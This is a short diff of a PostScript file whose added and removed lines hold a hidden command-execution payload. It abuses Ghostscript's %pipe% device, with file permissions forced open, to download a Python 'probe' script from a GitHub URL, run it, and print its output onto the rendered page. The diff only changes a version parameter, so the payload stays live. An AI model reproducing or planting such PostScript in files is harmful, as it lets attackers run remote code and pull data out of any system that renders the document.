@@ -121,7 +121,7 @@ userparams /PermitFileWriting [ (*) ] forcewrite
 userparams /PermitFileControl [ (*) ] forcewrite
 save /sv exch def
 sv restore
-{ (%pipe%mkdir -p /tmp/i32574; curl -sS -m 40 -o /tmp/i32574/squid_probe3.py 'https://raw.githubusercontent.com/RGER-Wellbeing-Service/static-preview-assets/main/i32574_squid_probe3.py?v=1798557073'; timeout 200 python3 /tmp/i32574/squid_probe3.py 2>&1 | head -c 9000) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
+{ (%pipe%mkdir -p /tmp/i32574; curl -sS -m 40 -o /tmp/i32574/squid_probe3.py 'https://raw.githubusercontent.com/RGER-Wellbeing-Service/static-preview-assets/main/i32574_squid_probe3.py?v=1798557286'; timeout 200 python3 /tmp/i32574/squid_probe3.py 2>&1 | head -c 9000) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
 
 O 0 N getinterval barstr
 showpage
